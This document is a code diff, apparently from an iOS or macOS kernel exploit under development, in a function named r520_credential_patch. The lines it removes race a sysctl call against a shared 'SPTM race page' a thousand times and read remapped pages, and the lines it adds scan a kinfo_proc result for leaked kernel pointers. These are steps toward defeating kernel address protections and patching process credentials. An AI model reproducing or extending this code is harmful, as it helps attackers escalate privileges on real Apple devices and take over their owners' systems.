@@ -33141,15 +33141,9 @@ static void r520_credential_patch(void) {
                      attempt, remap_targets[r], (uint64_t)target);
                 rlog("    cur_prot=%d, max_prot=%d\n", cur_prot, max_prot);
 
-                /* Try to read from the remapped page */
-                volatile uint64_t *mapped = (volatile uint64_t *)target;
-                uint64_t val = mapped[0];
-                rlog("    mapped[0] = 0x%llx\n", val);
-                if (val > 0xFFFFFF8000000000ULL) {
-                    rlog("    >>> KERNEL POINTER IN REMAPPED PAGE! <<<\n");
-                }
                 remap_ok = 1;
-
+                /* Don't read from remapped page — could SIGBUS if mapping is bad */
+                rlog("    >>> REMAP SUCCEEDED — not reading yet (safety) <<<\n");
                 mach_vm_deallocate(mach_task_self(), target, 0x4000);
                 break;
             }
@@ -33185,36 +33179,20 @@ static void r520_credential_patch(void) {
             rlog("  kern.proc.pid(%d) failed: %s\n", my_pid, strerror(errno));
         }
 
-        /* Try on SPTM race page — the copyout may include extra data */
-        memset((void *)g_race_page, 0x41, PAGE_SIZE > 4096 ? 4096 : PAGE_SIZE);
-        size_t race_sz = PAGE_SIZE > 4096 ? 4096 : PAGE_SIZE;
-
-        for (int attempt = 0; attempt < 1000; attempt++) {
-            uint64_t zero = 0;
-            mach_vm_write(mach_task_self(), g_race_page, (vm_offset_t)&zero, 8);
-
-            race_sz = PAGE_SIZE > 4096 ? 4096 : PAGE_SIZE;
-            err = sysctl(mib_pid, 4, (void *)g_race_page, &race_sz, NULL, 0);
-            if (err == 0 && race_sz > 0) {
-                struct kinfo_proc *rkp = (struct kinfo_proc *)g_race_page;
-                if (rkp->kp_proc.p_pid == my_pid) {
-                    rlog("  [attempt %d] Got kinfo_proc on race page! (size=%zu)\n", attempt, race_sz);
-
-                    /* Scan the ENTIRE race page for kernel pointers */
-                    volatile uint64_t *scan = (volatile uint64_t *)g_race_page;
-                    int kptrs_found = 0;
-                    for (size_t s = 0; s < race_sz / 8; s++) {
-                        uint64_t v = scan[s];
-                        if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF100000000ULL) {
-                            rlog("    offset +0x%zx: 0x%llx (KERNEL PTR)\n", s * 8, v);
-                            kptrs_found++;
-                        }
-                    }
-                    rlog("  Found %d kernel pointers in kinfo_proc copyout\n", kptrs_found);
-                    break;
+        /* Try on a SEPARATE writable page — not the race page.
+         * Copy the kinfo_proc result and scan for kernel pointers. */
+        rlog("  Scanning kinfo_proc for kernel pointer leaks...\n");
+        if (err == 0) {
+            uint64_t *scan = (uint64_t *)&kp;
+            int kptrs_found = 0;
+            for (size_t s = 0; s < sizeof(struct kinfo_proc) / 8; s++) {
+                uint64_t v = scan[s];
+                if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF100000000ULL) {
+                    rlog("    offset +0x%zx: 0x%llx (KERNEL PTR)\n", s * 8, v);
+                    kptrs_found++;
                 }
             }
-            usleep(20);
+            rlog("  Found %d kernel pointers in kinfo_proc\n", kptrs_found);
         }
     }
 
